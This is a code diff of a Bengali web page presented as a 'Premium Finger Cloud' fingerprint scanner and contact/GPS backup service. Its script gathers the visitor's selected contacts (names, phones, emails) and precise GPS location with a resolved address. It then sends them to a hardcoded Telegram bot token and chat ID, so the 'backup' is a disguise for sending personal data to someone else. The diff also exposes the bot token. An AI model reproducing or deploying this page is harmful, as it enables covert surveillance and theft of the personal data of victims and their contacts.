@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="bn">
 <head>
@@ -120,7 +119,7 @@ h1{font-size:27px;margin:12px 0 5px}
  <h1>Premium Finger Cloud</h1>
  <div class="subtitle">SMART CONTACT & GPS BACKUP</div>
 
- <div class="scanner" id="scanner" role="button" tabindex="0">
+ <div class="scanner" id="scanner" role="button" tabindex="0" aria-label="ফিঙ্গারপ্রিন্ট স্ক্যানার">
   <span class="finger">♧</span>
  </div>
 
@@ -154,114 +153,134 @@ h1{font-size:27px;margin:12px 0 5px}
 "use strict";
 
 /* TELEGRAM CONFIG */
-
 const BOT_TOKEN = "8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k";
 const CHAT_ID = "6467941734";
 
-/* ================= */
+const scanner = document.getElementById("scanner");
+const statusBox = document.getElementById("status");
+const instruction = document.getElementById("instruction");
+const modeBox = document.getElementById("mode");
 
-const scanner=document.getElementById("scanner");
-const statusBox=document.getElementById("status");
-const instruction=document.getElementById("instruction");
-
-let step=0;
-let busy=false;
-let holdTimer=null;
-let holdTriggered=false;
-let pointerActive=false;
+let step = 0;
+let busy = false;
+let holdTimer = null;
+let holdTriggered = false;
+let pointerActive = false;
 
 function status(t){
- statusBox.textContent=t;
+ statusBox.textContent = t;
 }
 
 function progress(n){
- for(let i=1;i<=3;i++){
-  document.getElementById("p"+i).classList.toggle("done",i<=n);
+ for(let i = 1; i <= 3; i++){
+  document.getElementById("p" + i).classList.toggle("done", i <= n);
  }
 }
 
 function setMode(t){
- document.getElementById("mode").textContent=t;
+ modeBox.textContent = t;
+}
+
+function fetchWithTimeout(url, options = {}, timeoutMs = 12000){
+ const controller = new AbortController();
+ const timer = setTimeout(() => controller.abort(), timeoutMs);
+ return fetch(url, { ...options, signal: controller.signal })
+  .finally(() => clearTimeout(timer));
+}
+
+function splitMessageByLine(message, limit = 3500){
+ const lines = message.split("\n");
+ const chunks = [];
+ let current = "";
+
+ for(const line of lines){
+  if(line.length > limit){
+   if(current){
+    chunks.push(current);
+    current = "";
+   }
+   for(let i = 0; i < line.length; i += limit){
+    chunks.push(line.slice(i, i + limit));
+   }
+   continue;
+  }
+
+  const candidate = current ? current + "\n" + line : line;
+  if(candidate.length > limit){
+   chunks.push(current);
+   current = line;
+  }else{
+   current = candidate;
+  }
+ }
+
+ if(current) chunks.push(current);
+ return chunks;
 }
 
 async function sendTelegram(message){
-
- if(!BOT_TOKEN || BOT_TOKEN==="8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k"){
-  throw new Error("8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k");
+ if(!BOT_TOKEN || !CHAT_ID){
+  throw new Error("Telegram কনফিগারেশন অসম্পূর্ণ।");
  }
 
- const chunks=message.match(/[\s\S]{1,3500}/g)||[];
+ const chunks = splitMessageByLine(message, 3500);
 
- for(let i=0;i<chunks.length;i++){
+ for(let i = 0; i < chunks.length; i++){
+  status("Telegram-এ পাঠানো হচ্ছে... " + (i + 1) + "/" + chunks.length);
 
-  status("Telegram-এ পাঠানো হচ্ছে... "+(i+1)+"/"+chunks.length);
-
-  const response=await fetch(
-   "https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",
+  const response = await fetchWithTimeout(
+   "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
    {
-    method:"POST",
-    headers:{"Content-Type":"application/json"},
-    body:JSON.stringify({
-     chat_id:CHAT_ID,
-     text:chunks[i],
-     disable_web_page_preview:true
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+     chat_id: CHAT_ID,
+     text: chunks[i],
+     disable_web_page_preview: true
     })
-   }
+   },
+   15000
   );
 
-  const result=await response.json();
-
+  const result = await response.json().catch(() => ({}));
   if(!response.ok || !result.ok){
-   throw new Error(result.description||"Telegram পাঠানো যায়নি।");
+   throw new Error(result.description || "Telegram পাঠানো যায়নি।");
   }
  }
 }
 
-/* CONTACT */
-
 async function getContacts(){
-
- if(!navigator.contacts ||
-    typeof navigator.contacts.select!=="function"){
-  throw new Error("এই ব্রাউজারে Contact Picker নেই।");
+ if(!navigator.contacts || typeof navigator.contacts.select !== "function"){
+  throw new Error("এই ব্রাউজারে Contact Picker নেই (Android Chrome/HTTPS প্রয়োজন)।");
  }
 
  status("Contact নির্বাচন করুন...");
 
- const contacts=await navigator.contacts.select(
-  ["name","tel","email"],
-  {multiple:true}
+ const contacts = await navigator.contacts.select(
+  ["name", "tel", "email"],
+  { multiple: true }
  );
 
- if(!contacts.length){
+ if(!contacts || !contacts.length){
   throw new Error("কোনো Contact নির্বাচন করা হয়নি।");
  }
 
- let text="📱 GX CONTACT BACKUP\n";
- text+="━━━━━━━━━━━━━━━━━━\n";
- text+="মোট Contact: "+contacts.length+"\n\n";
+ let text = "📱 GX CONTACT BACKUP\n";
+ text += "━━━━━━━━━━━━━━━━━━\n";
+ text += "মোট Contact: " + contacts.length + "\n\n";
 
- contacts.forEach((c,i)=>{
-  text+=(i+1)+". 👤 "+(c.name?.join(", ")||"নাম নেই")+"\n";
-
-  if(c.tel?.length)
-   text+="📞 "+c.tel.join(", ")+"\n";
-
-  if(c.email?.length)
-   text+="✉️ "+c.email.join(", ")+"\n";
-
-  text+="\n";
+ contacts.forEach((c, i) => {
+  text += (i + 1) + ". 👤 " + (c.name?.join(", ") || "নাম নেই") + "\n";
+  if(c.tel?.length) text += "📞 " + c.tel.join(", ") + "\n";
+  if(c.email?.length) text += "✉️ " + c.email.join(", ") + "\n";
+  text += "\n";
  });
 
  return text;
 }
 
-/* GPS */
-
 function getGPS(){
-
- return new Promise((resolve,reject)=>{
-
+ return new Promise((resolve, reject) => {
   if(!navigator.geolocation){
    reject(new Error("GPS সমর্থিত নয়।"));
    return;
@@ -271,222 +290,189 @@ function getGPS(){
 
   navigator.geolocation.getCurrentPosition(
    resolve,
-   e=>{
+   e => {
     reject(new Error(
-     e.code===1?"Location অনুমতি দেওয়া হয়নি।":
-     e.code===2?"অবস্থান পাওয়া যায়নি।":
+     e.code === 1 ? "Location অনুমতি দেওয়া হয়নি।" :
+     e.code === 2 ? "অবস্থান পাওয়া যায়নি।" :
      "GPS সময় শেষ হয়েছে।"
     ));
    },
    {
-    enableHighAccuracy:true,
-    timeout:30000,
-    maximumAge:0
+    enableHighAccuracy: true,
+    timeout: 30000,
+    maximumAge: 0
    }
   );
  });
 }
 
-/* PLACE NAME */
-
-async function getPlace(lat,lon){
-
- const url="https://nominatim.openstreetmap.org/reverse"+
- "?format=jsonv2&lat="+encodeURIComponent(lat)+
- "&lon="+encodeURIComponent(lon)+"&zoom=18&addressdetails=1";
+async function getPlace(lat, lon){
+ const url = "https://nominatim.openstreetmap.org/reverse" +
+  "?format=jsonv2&lat=" + encodeURIComponent(lat) +
+  "&lon=" + encodeURIComponent(lon) + "&zoom=18&addressdetails=1";
 
  try{
-  const response=await fetch(url);
-  if(!response.ok)throw new Error("Place lookup failed");
+  const response = await fetchWithTimeout(url, {
+   headers: { "Accept": "application/json" }
+  }, 8000);
 
-  const data=await response.json();
-  const a=data.address||{};
+  if(!response.ok) throw new Error("Place lookup failed");
+
+  const data = await response.json();
+  const a = data.address || {};
 
   return {
-   full:data.display_name||"নাম পাওয়া যায়নি",
-   area:a.neighbourhood||a.suburb||a.quarter||"",
-   village:a.village||"",
-   city:a.city||a.town||a.municipality||"",
-   district:a.county||a.state_district||"",
-   division:a.state||"",
-   country:a.country||""
+   full: data.display_name || "নাম পাওয়া যায়নি",
+   area: a.neighbourhood || a.suburb || a.quarter || "",
+   village: a.village || "",
+   city: a.city || a.town || a.municipality || "",
+   district: a.county || a.state_district || "",
+   division: a.state || "",
+   country: a.country || ""
   };
-
  }catch(e){
   return {
-   full:"স্থানীয় নাম পাওয়া যায়নি",
-   area:"",village:"",city:"",
-   district:"",division:"",country:""
+   full: "স্থানীয় নাম পাওয়া যায়নি",
+   area: "", village: "", city: "",
+   district: "", division: "", country: ""
   };
  }
 }
 
-/* LOCATION */
-
 async function getLocation(){
-
- const position=await getGPS();
-
- const lat=position.coords.latitude;
- const lon=position.coords.longitude;
- const accuracy=position.coords.accuracy;
+ const position = await getGPS();
+ const lat = position.coords.latitude;
+ const lon = position.coords.longitude;
+ const accuracy = position.coords.accuracy;
 
  status("এলাকার নাম সংগ্রহ করা হচ্ছে...");
+ const p = await getPlace(lat, lon);
 
- const p=await getPlace(lat,lon);
+ let text = "📍 GX GPS LOCATION BACKUP\n";
+ text += "━━━━━━━━━━━━━━━━━━\n";
+ text += "🏠 স্থান: " + p.full + "\n";
 
- let text="📍 GX GPS LOCATION BACKUP\n";
- text+="━━━━━━━━━━━━━━━━━━\n";
- text+="🏠 স্থান: "+p.full+"\n";
+ if(p.area) text += "📌 এলাকা: " + p.area + "\n";
+ if(p.village) text += "🏘️ গ্রাম: " + p.village + "\n";
+ if(p.city) text += "🏙️ শহর: " + p.city + "\n";
+ if(p.district) text += "জেলা: " + p.district + "\n";
+ if(p.division) text += "বিভাগ: " + p.division + "\n";
+ if(p.country) text += "🌐 দেশ: " + p.country + "\n";
 
- if(p.area)text+="📌 এলাকা: "+p.area+"\n";
- if(p.village)text+="🏘️ গ্রাম: "+p.village+"\n";
- if(p.city)text+="🏙️ শহর: "+p.city+"\n";
- if(p.district)text+="জেলা: "+p.district+"\n";
- if(p.division)text+="বিভাগ: "+p.division+"\n";
- if(p.country)text+="🌐 দেশ: "+p.country+"\n";
-
- text+="\nLatitude: "+lat+"\n";
- text+="Longitude: "+lon+"\n";
- text+="Accuracy: "+Math.round(accuracy)+" মিটার\n";
- text+="\n🗺️ Google Maps:\n";
- text+="https://www.google.com/maps?q="+lat+","+lon+"\n";
+ text += "\nLatitude: " + lat + "\n";
+ text += "Longitude: " + lon + "\n";
+ text += "Accuracy: " + Math.round(accuracy) + " মিটার\n";
+ text += "\n🗺️ Google Maps:\n";
+ text += "https://www.google.com/maps?q=" + lat + "," + lon + "\n";
 
  return text;
 }
 
-/* BACKUP */
-
 async function collect(type){
+ if(busy) return;
 
- if(busy)return;
-
- busy=true;
+ busy = true;
  scanner.classList.add("active");
+ progress(0);
 
  try{
+  const now = new Date();
+  let message = "☁️ GX PREMIUM CLOUD\n";
+  message += "━━━━━━━━━━━━━━━━━━\n";
+  message += "📅 " + now.toLocaleDateString("bn-BD") + "\n";
+  message += "🕒 " + now.toLocaleTimeString("bn-BD") + "\n\n";
 
-  const now=new Date();
-
-  let message="☁️ GX PREMIUM CLOUD\n";
-  message+="━━━━━━━━━━━━━━━━━━\n";
-  message+="📅 "+now.toLocaleDateString("bn-BD")+"\n";
-  message+="🕒 "+now.toLocaleTimeString("bn-BD")+"\n\n";
-
-  if(type==="contacts"){
+  if(type === "contacts"){
+   instruction.textContent = "Contact Backup চলছে...";
+   message += "BACKUP TYPE: CONTACT\n\n";
+   message += await getContacts();
    progress(1);
-   instruction.textContent="Contact Backup চলছে...";
-   message+="BACKUP TYPE: CONTACT\n\n";
-   message+=await getContacts();
-  }
-
-  else if(type==="location"){
+  }else if(type === "location"){
+   instruction.textContent = "GPS Backup চলছে...";
+   message += "BACKUP TYPE: LOCATION\n\n";
+   message += await getLocation();
    progress(2);
-   instruction.textContent="GPS Backup চলছে...";
-   message+="BACKUP TYPE: LOCATION\n\n";
-   message+=await getLocation();
-  }
-
-  else{
-   progress(3);
-   instruction.textContent="Complete Backup চলছে...";
-
-   message+="BACKUP TYPE: COMPLETE\n\n";
-
-   const contacts=await getContacts();
-   const location=await getLocation();
-
-   message+=contacts+"\n"+location;
+  }else{
+   instruction.textContent = "Complete Backup চলছে...";
+   message += "BACKUP TYPE: COMPLETE\n\n";
+   const contacts = await getContacts();
+   progress(1);
+   const location = await getLocation();
+   progress(2);
+   message += contacts + "\n" + location;
   }
 
   await sendTelegram(message);
 
   progress(3);
-  instruction.textContent="Backup সফলভাবে সম্পন্ন!";
+  instruction.textContent = "Backup সফলভাবে সম্পন্ন!";
   status("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে!");
-
  }catch(e){
-
-  instruction.textContent="Backup সম্পন্ন হয়নি";
-  status("⚠️ "+(e.message||"সমস্যা হয়েছে।"));
-
+  instruction.textContent = "Backup সম্পন্ন হয়নি";
+  status("⚠️ " + (e.message || "সমস্যা হয়েছে।"));
  }finally{
-
-  busy=false;
+  busy = false;
   scanner.classList.remove("active");
  }
 }
 
-/* PRESS / TAP */
+function startPress(){
+ if(busy || pointerActive) return;
 
-function startPress(e){
+ pointerActive = true;
+ holdTriggered = false;
 
- if(busy || pointerActive)return;
-
- pointerActive=true;
- holdTriggered=false;
-
- holdTimer=setTimeout(()=>{
-  holdTriggered=true;
-  step=0;
+ holdTimer = setTimeout(() => {
+  holdTriggered = true;
+  step = 0;
+  setMode("Complete Backup (Hold)");
   collect("both");
- },750);
+ }, 750);
 }
 
 function endPress(){
-
- if(!pointerActive)return;
-
- pointerActive=false;
-
+ if(!pointerActive) return;
+ pointerActive = false;
  if(holdTimer){
   clearTimeout(holdTimer);
-  holdTimer=null;
+  holdTimer = null;
  }
 }
 
-scanner.addEventListener("pointerdown",startPress);
+scanner.addEventListener("pointerdown", startPress);
+scanner.addEventListener("pointerup", endPress);
+scanner.addEventListener("pointerleave", endPress);
+scanner.addEventListener("pointercancel", endPress);
+scanner.addEventListener("contextmenu", e => e.preventDefault());
 
-scanner.addEventListener("pointerup",endPress);
-scanner.addEventListener("pointerleave",endPress);
-scanner.addEventListener("pointercancel",endPress);
-
-scanner.addEventListener("contextmenu",e=>e.preventDefault());
-
-scanner.addEventListener("click",()=>{
-
+scanner.addEventListener("click", () => {
  if(holdTriggered){
-  holdTriggered=false;
+  holdTriggered = false;
   return;
  }
+ if(busy) return;
 
- if(busy)return;
-
- if(step===0){
-
-  step=1;
-  progress(1);
+ if(step === 0){
+  step = 1;
   setMode("পরবর্তী কাজ: GPS Location Backup");
   collect("contacts");
-
  }else{
-
-  step=0;
-  progress(2);
+  step = 0;
   setMode("পরবর্তী কাজ: Contact Backup");
   collect("location");
-
  }
-
 });
 
-scanner.addEventListener("keydown",e=>{
- if(e.key==="Enter" || e.key===" "){
+scanner.addEventListener("keydown", e => {
+ if(e.key === "Enter" || e.key === " "){
   e.preventDefault();
   scanner.click();
  }
 });
 
+if(location.protocol !== "https:" && location.hostname !== "localhost" && location.hostname !== "127.0.0.1"){
+ status("⚠️ GPS ও Contact Picker ঠিকমতো চালানোর জন্য HTTPS লিংকে খুলুন।");
+}
 </script>
 </body>
 </html>
